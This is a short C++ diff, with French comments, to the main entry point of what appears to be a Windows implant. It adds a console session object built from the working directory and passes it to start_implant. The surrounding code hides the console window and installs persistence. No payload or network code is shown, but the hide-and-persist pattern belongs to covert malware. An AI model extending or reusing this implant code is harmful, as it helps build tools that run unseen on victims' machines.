@@ -1,4 +1,6 @@
 #include "beacon.h"
+#include "commands.h"
+#include "commands_internal.h" 
 #include "persistence.h"
 #include "service.h"
 #include "log.h"
@@ -33,6 +35,18 @@ bool acquire_single_instance() {
 
 }  // namespace
 
+namespace {
+
+// Construit une session a partir du cwd du process. Utilisee en mode
+// console uniquement (le mode service a sa propre init dans service_main).
+Session make_console_session() {
+    Session session;
+    session.cwd = cmd::current_directory();
+    return session;
+}
+
+}  // namespace
+
 int main(int argc, char** argv) {
     // Mode installation explicite via la ligne de commande
     if (argc > 1 && std::string(argv[1]) == "--install") {
@@ -58,12 +72,14 @@ int main(int argc, char** argv) {
         }
 
         ShowWindow(GetConsoleWindow(), SW_HIDE);
-        start_implant();
+        Session session = make_console_session();
+        start_implant(session);
         return 0;
 #else
         // En Debug : persistance immediate, logs en direct.
         install_persistence();
-        start_implant();
+        Session session = make_console_session();
+        start_implant(session);
         return 0;
 #endif
     }
